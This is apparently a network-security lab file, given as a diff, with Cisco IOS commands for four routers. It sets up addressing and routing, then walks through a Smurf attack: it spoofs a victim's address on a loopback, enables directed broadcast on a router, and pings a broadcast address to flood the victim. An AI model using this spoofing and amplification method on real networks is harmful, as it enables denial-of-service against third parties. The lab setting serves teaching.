@@ -1,0 +1,66 @@
+Task 1: Initial Configuration
+
+R1#conf t
+R1(config)#int gi0/0
+R1(config-if)#ip add 11.11.11.1 255.255.255.0
+R1(config-if)#no shutdown
+----------------------------------------------------
+R2#conf t
+R2(config)#int gi0/0
+R2(config-if)#ip add 11.11.11.2 255.255.255.0
+R2(config-if)#no shutdown
+R2(config)#int gi0/1
+R2(config-if)#ip add 22.22.22.2 255.255.255.0
+R2(config-if)#no shutdown
+R2(config)#int gi0/2
+R2(config-if)#ip add 33.33.33.2 255.255.255.0
+R2(config-if)#no shutdown
+-----------------------------------------------------
+R3#conf t
+R3(config)#int gi0/0
+R3(config-if)#ip add 22.22.22.3 255.255.255.0
+R3(config-if)#no shutdown
+-----------------------------------------------------
+R4#conf t
+R4(config)#int gi0/0
+R4(config-if)#ip add 33.33.33.4 255.255.255.0
+R4(config-if)#no shutdown
+
+R1#conf t
+R1(config)#ip route 0.0.0.0 0.0.0.0 11.11.11.2
+-----------------------------------------------------
+R3#conf t
+R3(config)#ip route 0.0.0.0 0.0.0.0 22.22.22.2
+-----------------------------------------------------
+R4#conf t
+R4(config)#ip route 0.0.0.0 0.0.0.0 33.33.33.2
+
+R1#conf t
+R1(config)#ip route 0.0.0.0 0.0.0.0 11.11.11.2
+
+R1#ping 33.33.33.4
+type escape sequence to abort.
+Sending 5, 100-byte ICMP Echos to 33.33.33.4, timeout is 2 seconds:
+!!!!!
+Success rate is 100 percent (5/5), round-trip min/avg/max = 7/8/11 ms
+R1#
+
+
+Task 2: Perform Smurf Attack(Reflection):
+
+
+R1#conf t
+R1(config)#int lo 1
+R1(config-if)#ip add 22.22.22.3 255.255.255.0
+R1(config-if)#no shut
+
+R3#debug ip icmp
+
+
+Task 3: Perform Smurf Attack (Amplification):
+
+R2#conf t
+R2(config)#int Gi0/2
+R2(config-if)#ip directed-broadcast
+
+R1#ping 33.33.33.255 source loopback 1
